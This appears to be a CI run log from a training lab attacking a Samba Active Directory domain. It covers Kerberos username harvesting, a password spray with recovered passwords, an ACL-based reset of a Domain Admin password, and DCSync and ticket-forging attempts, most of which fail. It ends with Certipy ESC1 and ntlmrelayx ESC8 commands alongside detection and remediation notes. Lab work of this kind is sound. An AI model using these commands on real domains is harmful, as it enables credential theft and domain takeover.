@@ -1,0 +1,665 @@
+[*] Lab container detected
+
+########## labs/01-recon-and-enumeration ##########
+
+=== 1.1 TCP service discovery ===
+
+Starting Nmap 7.98 ( https://nmap.org ) at 2026-12-07 11:28 +0000
+Nmap scan report for localhost (127.0.0.1)
+Host is up (0.00056s latency).
+
+PORT     STATE  SERVICE    VERSION
+53/tcp   closed domain
+88/tcp   open   tcpwrapped
+135/tcp  open   tcpwrapped
+139/tcp  open   tcpwrapped
+389/tcp  open   tcpwrapped
+445/tcp  open   tcpwrapped
+464/tcp  open   tcpwrapped
+636/tcp  open   tcpwrapped
+3268/tcp open   tcpwrapped
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 0.17 seconds
+
+=== 1.2 AD DNS SRV records (pre-auth domain discovery) ===
+
+[*] _ldap._tcp.LAB.LOCAL
+;; communications error to 127.0.0.1#5353: timed out
+0 100 389 dc01.lab.local.
+[*] _kerberos._tcp.LAB.LOCAL
+0 100 88 dc01.lab.local.
+[*] _gc._tcp.LAB.LOCAL
+0 100 3268 dc01.lab.local.
+
+=== 1.3 LDAP RootDSE (unauthenticated) ===
+
+ldap_result: Can't contact LDAP server (-1)
+
+=== 1.4 Anonymous bind against the domain root ===
+
+ldap_result: Can't contact LDAP server (-1)
+
+[RESULT] anonymous read of the domain root is DENIED (expected hardening)
+
+=== 1.5 SMB share listing (null session) ===
+
+Anonymous login successful
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	sysvol          Disk
+	netlogon        Disk
+	IPC$            IPC       IPC Service (Samba 4.17.12-Debian)
+SMB1 disabled -- no workgroup available
+
+=== 1.6 RPC endpoint mapper (unauthenticated) ===
+
+[*] listing what the EPM exposes on 135/tcp - a standard next step after a port scan
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/rpcdump.py", line 32, in <module>
+    from impacket import uuid, version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+[meta] lab 01 status=fail checks=8 files=7 bytes=2731
+
+============================================================
+[FAIL] lab 01 - Reconnaissance and unauthenticated enumeration
+============================================================
+[!] labs/01-recon-and-enumeration reported a failure (evidence retained for triage)
+
+########## labs/02-username-harvest-and-spray ##########
+
+=== 2.1 Username harvesting via the Kerberos AS-REQ error oracle (nmap) ===
+
+[*] wordlist: <repo>/wordlists/users.txt (25 names)
+Starting Nmap 7.98 ( https://nmap.org ) at 2026-12-07 11:28 +0000
+Nmap scan report for localhost (127.0.0.1)
+Host is up (0.000016s latency).
+
+PORT   STATE SERVICE
+88/tcp open  kerberos-sec
+| krb5-enum-users:
+| Discovered Kerberos principals
+|     svc_sql@LAB.LOCAL
+|     asrep.svc@LAB.LOCAL
+|     ceo@LAB.LOCAL
+|     j.smith@LAB.LOCAL
+|     krbtgt@LAB.LOCAL
+|     alice.admin@LAB.LOCAL
+|     bob.user@LAB.LOCAL
+|     svc_backup@LAB.LOCAL
+|     hd.support@LAB.LOCAL
+|     administrator@LAB.LOCAL
+|_    guest@LAB.LOCAL
+
+Nmap done: 1 IP address (1 host up) scanned in 0.07 seconds
+
+=== 2.2 Username harvesting with Impacket (normalised output) ===
+
+[+] VALID USERNAME: administrator (exists, KDC error 24)
+[+] VALID USERNAME: alice.admin (exists, KDC error 24)
+[+] VALID USERNAME: ceo (exists, KDC error 24)
+[+] VALID USERNAME: bob.user (exists, KDC error 24)
+[+] VALID USERNAME: j.smith (exists, KDC error 24)
+[+] VALID USERNAME: hd.support (exists, KDC error 24)
+[+] VALID USERNAME: svc_sql (exists, KDC error 24)
+[+] VALID USERNAME: svc_backup (exists, KDC error 24)
+[+] VALID USERNAME: asrep.svc (exists, KDC error 24)
+[+] VALID USERNAME: krbtgt (exists, KDC error 24)
+[?] guest: error:KeyError (KDC error None)
+[-] admin: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] helpdesk: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] finance: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] sqladmin: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] backup: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] svc_web: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] svc_mail: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] john.doe: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] jane.doe: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] m.okafor: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] t.adeyemi: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] test.user: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] user1: KDC_ERR_C_PRINCIPAL_UNKNOWN
+[-] intern: KDC_ERR_C_PRINCIPAL_UNKNOWN
+
+[*] valid accounts: 10
+[*] valid accounts discovered: 10
+
+=== 2.3 Seasonal-password spray (three attempts per account) ===
+
+[*] Lockout policy: 5 attempts / 15 minutes - three attempts cannot lock an account
+
+--- password: Spring2026! ---
+[-] administrator    invalid
+[-] alice.admin      invalid
+[-] ceo              invalid
+[-] bob.user         invalid
+[+] j.smith          valid
+[-] hd.support       invalid
+[-] svc_sql          invalid
+[-] svc_backup       invalid
+[-] asrep.svc        invalid
+[-] krbtgt           invalid
+
+[*] password tried : Spring2026!
+[*] accounts tried : 10
+[*] valid          : 1 ['j.smith']
+
+--- password: Support2026! ---
+[-] administrator    invalid
+[-] alice.admin      invalid
+[-] ceo              invalid
+[-] bob.user         invalid
+[-] j.smith          invalid
+[+] hd.support       valid
+[-] svc_sql          invalid
+[-] svc_backup       invalid
+[-] asrep.svc        invalid
+[-] krbtgt           invalid
+
+[*] password tried : Support2026!
+[*] accounts tried : 10
+[*] valid          : 1 ['hd.support']
+
+--- password: Winter2026! ---
+[-] administrator    invalid
+[-] alice.admin      invalid
+[-] ceo              invalid
+[-] bob.user         invalid
+[-] j.smith          invalid
+[-] hd.support       invalid
+[-] svc_sql          invalid
+[-] svc_backup       invalid
+[-] asrep.svc        invalid
+[-] krbtgt           invalid
+
+[*] password tried : Winter2026!
+[*] accounts tried : 10
+[*] valid          : 0
+
+[*] valid spray hits:
+hd.support	Support2026!
+j.smith	Spring2026!
+
+=== 2.4 Credential validation and identity of the compromised accounts ===
+
+[*] LAB\j.smith -> valid
+
+[*] authentication : ldaps/636
+[*] identity       : CN=j.smith,CN=Users,DC=lab,DC=local
+[*] sAMAccountName : j.smith
+[*] objectSid      : b'\x01\x05\x00\x00\x00\x00\x00\x05\x15\x00\x00\x00\x99\x97\xd2@9\x1f|\xa2RD\xd5\xeeU\x04\x00\x00'
+[*] adminCount     : -
+[*] description    : Finance analyst (weak password)
+[*] memberOf:
+      (none)
+Traceback (most recent call last):
+  File "<repo>/tools/ad_whoami.py", line 74, in <module>
+    raise SystemExit(main())
+                     ^^^^^^
+  File "<repo>/tools/ad_whoami.py", line 66, in main
+    json.dump(data, fh, indent=2)
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/__init__.py", line 179, in dump
+    for chunk in iterable:
+                 ^^^^^^^^
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 432, in _iterencode
+    yield from _iterencode_dict(o, _current_indent_level)
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 406, in _iterencode_dict
+    yield from chunks
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 439, in _iterencode
+    o = _default(o)
+        ^^^^^^^^^^^
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 180, in default
+    raise TypeError(f'Object of type {o.__class__.__name__} '
+TypeError: Object of type bytes is not JSON serializable
+
+[*] LAB\hd.support -> valid
+
+[*] authentication : ldaps/636
+[*] identity       : CN=hd.support,CN=Users,DC=lab,DC=local
+[*] sAMAccountName : hd.support
+[*] objectSid      : b'\x01\x05\x00\x00\x00\x00\x00\x05\x15\x00\x00\x00\x99\x97\xd2@9\x1f|\xa2RD\xd5\xeeV\x04\x00\x00'
+[*] adminCount     : -
+[*] description    : Helpdesk technician
+[*] memberOf:
+      CN=Helpdesk,CN=Users,DC=lab,DC=local
+Traceback (most recent call last):
+  File "<repo>/tools/ad_whoami.py", line 74, in <module>
+    raise SystemExit(main())
+                     ^^^^^^
+  File "<repo>/tools/ad_whoami.py", line 66, in main
+    json.dump(data, fh, indent=2)
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/__init__.py", line 179, in dump
+    for chunk in iterable:
+                 ^^^^^^^^
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 432, in _iterencode
+    yield from _iterencode_dict(o, _current_indent_level)
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 406, in _iterencode_dict
+    yield from chunks
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 439, in _iterencode
+    o = _default(o)
+        ^^^^^^^^^^^
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 180, in default
+    raise TypeError(f'Object of type {o.__class__.__name__} '
+TypeError: Object of type bytes is not JSON serializable
+
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/GetADUsers.py", line 35, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+[meta] lab 02 status=pass checks=6 files=11 bytes=9615
+
+============================================================
+[PASS] lab 02 - Kerberos username harvesting and seasonal-password spray
+============================================================
+
+########## labs/03-asrep-roasting ##########
+
+=== 3.1 Request AS-REP for accounts without Kerberos pre-authentication ===
+
+[*] unauthenticated request: no credentials are supplied
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/GetNPUsers.py", line 41, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+
+[*] hashes captured: 0
+
+=== 3.2 Offline cracking ===
+
+[*] hashcat mode: unknown (etype parsed from the AS-REP prefix)
+[!] hashcat not available or unknown etype - hash retained as offline material
+[*] manual command: hashcat -m 18200 <repo>/labs/03-asrep-roasting/evidence/01-asrep-hashes.txt <repo>/wordlists/lab-passwords.txt
+
+=== 3.3 Validating the recovered credential ===
+
+[*] LAB\asrep.svc -> valid
+[meta] lab 03 status=fail checks=3 files=3 bytes=1010
+
+============================================================
+[FAIL] lab 03 - AS-REP roasting and offline cracking
+============================================================
+[!] labs/03-asrep-roasting reported a failure (evidence retained for triage)
+
+########## labs/04-kerberoasting ##########
+
+=== 4.1 Enumerate SPN-bearing accounts (authenticated as bob.user) ===
+
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/GetUserSPNs.py", line 42, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+
+=== 4.2 Request service tickets (any authenticated user may do this) ===
+
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/GetUserSPNs.py", line 42, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+
+[*] TGS hashes captured: 0
+
+=== 4.3 Offline cracking ===
+
+[!] hashcat not available or unknown etype - hash retained as offline material
+[meta] lab 04 status=fail checks=2 files=3 bytes=998
+
+============================================================
+[FAIL] lab 04 - Kerberoasting service accounts
+============================================================
+[!] labs/04-kerberoasting reported a failure (evidence retained for triage)
+
+########## labs/05-acl-abuse-password-reset ##########
+[*] Helpdesk SID: b'\x01\x05\x00\x00\x00\x00\x00\x05\x15\x00\x00\x00\x99\x97\xd2@9\x1f|\xa2RD\xd5\xeeO\x04\x00\x00'
+
+=== 5.1 Read the DACL of the Tier-0 account as a helpdesk user ===
+
+[*] identity: LAB\hd.support (member of Helpdesk, no admin rights)
+[*] target  : ceo (member of Domain Admins)
+
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:101: SyntaxWarning: invalid escape sequence '\V'
+  'S-1-5-83-0': 'NT VIRTUAL MACHINE\Virtual Machines',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:110: SyntaxWarning: invalid escape sequence '\P'
+  'S-1-5-32-554': 'BUILTIN\Pre-Windows 2000 Compatible Access',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:111: SyntaxWarning: invalid escape sequence '\R'
+  'S-1-5-32-555': 'BUILTIN\Remote Desktop Users',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:112: SyntaxWarning: invalid escape sequence '\I'
+  'S-1-5-32-557': 'BUILTIN\Incoming Forest Trust Builders',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:114: SyntaxWarning: invalid escape sequence '\P'
+  'S-1-5-32-558': 'BUILTIN\Performance Monitor Users',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:115: SyntaxWarning: invalid escape sequence '\P'
+  'S-1-5-32-559': 'BUILTIN\Performance Log Users',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:116: SyntaxWarning: invalid escape sequence '\W'
+  'S-1-5-32-560': 'BUILTIN\Windows Authorization Access Group',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:117: SyntaxWarning: invalid escape sequence '\T'
+  'S-1-5-32-561': 'BUILTIN\Terminal Server License Servers',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:118: SyntaxWarning: invalid escape sequence '\D'
+  'S-1-5-32-562': 'BUILTIN\Distributed COM Users',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:119: SyntaxWarning: invalid escape sequence '\C'
+  'S-1-5-32-569': 'BUILTIN\Cryptographic Operators',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:120: SyntaxWarning: invalid escape sequence '\E'
+  'S-1-5-32-573': 'BUILTIN\Event Log Readers',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:121: SyntaxWarning: invalid escape sequence '\C'
+  'S-1-5-32-574': 'BUILTIN\Certificate Service DCOM Access',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:122: SyntaxWarning: invalid escape sequence '\R'
+  'S-1-5-32-575': 'BUILTIN\RDS Remote Access Servers',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:123: SyntaxWarning: invalid escape sequence '\R'
+  'S-1-5-32-576': 'BUILTIN\RDS Endpoint Servers',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:124: SyntaxWarning: invalid escape sequence '\R'
+  'S-1-5-32-577': 'BUILTIN\RDS Management Servers',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:125: SyntaxWarning: invalid escape sequence '\H'
+  'S-1-5-32-578': 'BUILTIN\Hyper-V Administrators',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:126: SyntaxWarning: invalid escape sequence '\A'
+  'S-1-5-32-579': 'BUILTIN\Access Control Assistance Operators',
+/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py:127: SyntaxWarning: invalid escape sequence '\R'
+  'S-1-5-32-580': 'BUILTIN\Remote Management Users',
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/dacledit.py", line 38, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+
+=== 5.2 Reset the Tier-0 password using the misconfigured ACL ===
+
+[*] no Domain Admin credential is used in this step
+[*] attacker  : LAB\hd.support
+[*] target DN : CN=ceo,CN=Users,DC=lab,DC=local
+[*] LDAP result: 0 success
+[+] password for ceo reset to the requested value
+
+=== 5.3 Authenticate as the compromised Tier-0 identity ===
+
+[*] authentication : ldaps/636
+[*] identity       : CN=ceo,CN=Users,DC=lab,DC=local
+[*] sAMAccountName : ceo
+[*] objectSid      : b'\x01\x05\x00\x00\x00\x00\x00\x05\x15\x00\x00\x00\x99\x97\xd2@9\x1f|\xa2RD\xd5\xeeS\x04\x00\x00'
+[*] adminCount     : -
+[*] description    : Chief executive (Tier 0)
+[*] memberOf:
+      CN=Domain Admins,CN=Users,DC=lab,DC=local
+Traceback (most recent call last):
+  File "<repo>/tools/ad_whoami.py", line 74, in <module>
+    raise SystemExit(main())
+                     ^^^^^^
+  File "<repo>/tools/ad_whoami.py", line 66, in main
+    json.dump(data, fh, indent=2)
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/__init__.py", line 179, in dump
+    for chunk in iterable:
+                 ^^^^^^^^
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 432, in _iterencode
+    yield from _iterencode_dict(o, _current_indent_level)
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 406, in _iterencode_dict
+    yield from chunks
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 439, in _iterencode
+    o = _default(o)
+        ^^^^^^^^^^^
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/json/encoder.py", line 180, in default
+    raise TypeError(f'Object of type {o.__class__.__name__} '
+TypeError: Object of type bytes is not JSON serializable
+
+=== 5.4 Negative control: a standard user cannot perform the same write ===
+
+[!] reset refused: error in module acl: insufficient access rights during LDB_MODIFY (50)
+[*] attacker  : LAB\bob.user
+[*] target DN : CN=ceo,CN=Users,DC=lab,DC=local
+[*] LDAP result: 50 insufficientAccessRights
+
+[*] the negative control is expected to fail with insufficient access rights
+
+=== 5.5 The previous CEO password no longer works ===
+
+[*] LAB\ceo -> valid
+grep: invalid option -- '>'
+Usage: grep [OPTION]... PATTERNS [FILE]...
+Try 'grep --help' for more information.
+[meta] lab 05 status=fail checks=5 files=6 bytes=5885
+
+============================================================
+[FAIL] lab 05 - ACL abuse: reset a Tier-0 password through GenericAll
+============================================================
+[!] labs/05-acl-abuse-password-reset reported a failure (evidence retained for triage)
+
+########## labs/06-dcsync ##########
+
+=== 6.0 Replicate the domain database ===
+
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/secretsdump.py", line 61, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+
+[!] ceo could not replicate - retrying with the built-in Administrator
+[!] (Samba ACL defaults differ from Windows; the evidence records which identity succeeded)
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/secretsdump.py", line 61, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+
+[*] DCSync identity: LAB\Administrator (fallback: ceo replication was refused)
+[!] no .ntds file produced
+
+=== 6.1 Index the replicated hashes ===
+
+[!] missing <repo>/labs/06-dcsync/evidence/01-dcsync-dump.txt
+[!] required accounts missing: ['krbtgt', 'Administrator']
+[*] accounts indexed : 0
+[*] machine accounts : -
+
+=== 6.2 Domain identity for ticket forging ===
+
+[*] bound via ldaps/636
+domain SID: b'\x01\x04\x00\x00\x00\x00\x00\x05\x15\x00\x00\x00\x99\x97\xd2@9\x1f|\xa2RD\xd5\xee'
+[*] accounts indexed: 0
+[meta] lab 06 status=fail checks=6 files=6 bytes=1467
+
+============================================================
+[FAIL] lab 06 - DCSync: replicating the domain password database
+============================================================
+[!] labs/06-dcsync reported a failure (evidence retained for triage)
+
+########## labs/07-golden-ticket ##########
+[*] krbtgt NT hash: MISSING
+[meta] lab 07 status=fail checks=1 files=0 bytes=0
+
+============================================================
+[FAIL] lab 07 - Golden ticket: forging a TGT with the krbtgt key
+============================================================
+[!] labs/07-golden-ticket reported a failure (evidence retained for triage)
+
+########## labs/08-silver-ticket ##########
+[*] DC01$ NT hash: MISSING
+[meta] lab 08 status=fail checks=1 files=0 bytes=0
+
+============================================================
+[FAIL] lab 08 - Silver ticket: forging a CIFS service ticket with the DC machine key
+============================================================
+[!] labs/08-silver-ticket reported a failure (evidence retained for triage)
+
+########## labs/09-ticket-analysis-detection ##########
+
+=== 9.1 Obtain a legitimate TGT from the KDC (reference ticket) ===
+
+Traceback (most recent call last):
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/bin/getTGT.py", line 29, in <module>
+    from impacket import version
+  File "/opt/hostedtoolcache/Python/3.12.16/x64/lib/python3.12/site-packages/impacket/version.py", line 12, in <module>
+    import pkg_resources
+ModuleNotFoundError: No module named 'pkg_resources'
+
+[!] no ccache written
+[!] no legitimate TGT
+[!] missing lab 07 cache
+[!] missing lab 08 cache
+[meta] lab 09 status=fail checks=1 files=1 bytes=444
+
+============================================================
+[FAIL] lab 09 - Ticket forensics: KDC-issued vs forged Kerberos tickets
+============================================================
+[!] labs/09-ticket-analysis-detection reported a failure (evidence retained for triage)
+
+########## labs/10-adcs-esc-reference ##########
+
+=== 10.1 Scope and why this lab is a reference ===
+
+This lab targets Active Directory Certificate Services (ADCS).
+
+The lab DC in this repository is Samba 4.x. Samba does not implement ADCS:
+there is no Certification Authority, no certificate templates, no Web
+Enrollment endpoint and no ICertPassage RPC interface. The ESC techniques below
+therefore cannot be demonstrated against LAB.LOCAL.
+
+Rather than fabricate output, this lab ships:
+  * the vulnerability conditions to look for,
+  * the exact Certipy commands a tester would run against a Windows CA,
+  * the expected output shape,
+  * the detection events a CA/DC would produce,
+  * the remediation.
+
+To execute it for real, deploy a Windows Server with the ADCS role and a
+vulnerable template in a disposable lab (see README.md).
+
+=== 10.2 ESC taxonomy (conditions that make a CA abusable) ===
+
+ESC1  Enrollee-supplied subject + client-auth EKU + low-privileged enrollment.
+      Request a certificate with SAN=administrator, authenticate with PKINIT.
+ESC2  Any Purpose EKU or no EKU. The certificate can be used for client auth
+      and, with an enrollment agent, to sign other requests.
+ESC3  Enrollment Agent template available to low-privileged users. Request a
+      cert "on behalf of" a Domain Admin.
+ESC4  A low-privileged principal has write access to a certificate template
+      object. Modify it into ESC1, then enroll.
+ESC5  Weak ACLs on the CA object, the NTAuthCertificates object, or the PKI
+      container - e.g. the ability to publish a rogue CA.
+ESC6  EDITF_ATTRIBUTESUBJECTALTNAME2 set on the CA. Any template can then carry
+      an attacker-chosen SAN, even without ESC1.
+ESC7  ManageCA / ManageCertificates rights on the CA. Approve pending requests,
+      enable SAN, or issue arbitrary certificates.
+ESC8  NTLM relay to an HTTP enrollment endpoint (Web Enrollment /certsrv/ or
+      the Certificate Enrollment Service). Relay a DC's authentication and
+      obtain a certificate for the DC machine account.
+ESC9  Weak certificate mapping (StrongCertificateBindingEnforcement < 2) plus
+      write access to a user's userPrincipalName. Map a controlled cert to a
+      privileged account.
+ESC10 Weak mapping with write access to a user's altSecurityIdentities or
+      sAMAccountName.
+ESC11 NTLM relay to the ICertPassage RPC interface (no HTTP endpoint needed).
+ESC13 Issuance policy linked to a group, granting that group's privileges to
+      any certificate issued under the policy.
+ESC15 EKUwu (CVE-2024-49019): schema-v1 template with Application Policies
+      allows an attacker to inject an arbitrary EKU at request time.
+
+=== 10.3 ESC1 proof of concept (run against a Windows CA, not this lab) ===
+
+# 1. Discover vulnerable templates as any domain user
+certipy find -u hd.support@lab.local -p 'Support2026!' \
+  -dc-ip 10.0.0.10 -vulnerable -stdout
+
+# Expected (abridged):
+#   Template Name      : Vuln-User
+#   Enabled            : True
+#   Client Authentication: True
+#   Enrollee Supplies Subject: True
+#   [!] Vulnerabilities : ESC1
+#   [!] Enrollment Rights : LAB.LOCAL\Domain Users
+
+# 2. Request a certificate as Domain Admin
+certipy req -u hd.support@lab.local -p 'Support2026!' \
+  -ca LAB-CA -template Vuln-User \
+  -upn administrator@lab.local \
+  -dc-ip 10.0.0.10
+
+# Expected:
+#   [*] Requesting certificate ...
+#   [*] Saved certificate and private key to 'administrator.pfx'
+
+# 3. Use the certificate to obtain a TGT (PKINIT)
+certipy auth -pfx administrator.pfx -dc-ip 10.0.0.10
+
+# Expected:
+#   [*] Using principal: administrator@lab.local
+#   [*] Got TGT
+#   [*] Saved credential cache to 'administrator.ccache'
+#   [*] Trying to retrieve NT hash for 'administrator'
+#   Administrator:500:aad3b435b51404eeaad3b435b51404ee:<ntlm>:<...>
+
+# 4. ESC8 variant: relay a coerced DC authentication to the CA
+#    (impacket ntlmrelayx + PetitPotam/PrinterBug/DFSCoerce)
+ntlmrelayx.py -t http://lab-ca.lab.local/certsrv/certfnsh.asp \
+  -smb2support --adcs --template DomainController
+
+=== 10.4 Detection ===
+
+CA-side events (Windows):
+  4886  Certificate Services received a certificate request
+  4887  Certificate Services approved a certificate request and issued it
+  4899  A Certificate Services template was updated        (ESC4)
+  4900  Certificate Services template security was updated (ESC4)
+  4898  Certificate Services loaded a template
+
+Correlate:
+  * a 4887 issued to a low-privileged requester for a template with
+    client-auth EKU,
+  * a 4768 PKINIT TGT request for an account that did not just log on,
+  * a template object modification (5136 on CN=Certificate Templates,)
+    followed by new enrollments,
+  * HTTP POSTs to /certsrv/certfnsh.asp carrying an NTLM Authorization header
+    from a machine account of a DC (ESC8),
+  * the Certipy default certificate name / subject patterns (easy to change,
+    low fidelity).
+
+Sigma rules for 4886/4887/4899 live in detection/sigma/.
+
+=== 10.5 Remediation ===
+
+* Remove Supply in request (CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT) from every
+  template that has a client-auth EKU, unless the template is scoped to a
+  privileged enrollment group.
+* Remove Any Purpose / no-EKU templates, or restrict enrollment.
+* Require CA manager approval for sensitive templates.
+* Remove EDITF_ATTRIBUTESUBJECTALTNAME2 from the CA:
+    certutil -setreg policy\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2
+    net stop certsvc && net start certsvc
+* Disable Web Enrollment and CES if not needed; if needed, require EPA and
+  disable NTLM, and never expose them to untrusted networks.
+* Audit template ACLs (ESC4) and CA role assignments (ESC7) quarterly.
+* Set StrongCertificateBindingEnforcement=2 and enable KB5014754
+  strong mapping to close ESC9/ESC10.
+* Treat the CA as Tier 0: it can mint a Domain Admin credential on demand.
+[meta] lab 10 status=reference checks=0 files=5 bytes=5776
+
+============================================================
+[REFERENCE] lab 10 - ADCS ESC1/ESC8 abuse (reference - requires a Windows CA)
+============================================================
+
+########## post-processing ##########
+[sanitize] scanned 109 text files, rewrote 14
+[refresh] lab 01: 7 files, 2719 bytes
+[refresh] lab 02: 11 files, 9328 bytes
+[refresh] lab 03: 3 files, 896 bytes
+[refresh] lab 04: 3 files, 998 bytes
+[refresh] lab 05: 6 files, 5771 bytes
+[refresh] lab 06: 6 files, 1410 bytes
+[refresh] lab 07: 0 files, 0 bytes
+[refresh] lab 08: 0 files, 0 bytes
+[refresh] lab 09: 1 files, 444 bytes
+[refresh] lab 10: 5 files, 5776 bytes
+[report] 10 labs -> reports/lab-report.md (1 pass, 0 partial, 8 fail)
+[report] 42 evidence files, 27342 bytes -> reports/evidence-manifest.json
+[readme] status block refreshed
+
+[!] One or more solvers failed - inspect the evidence above
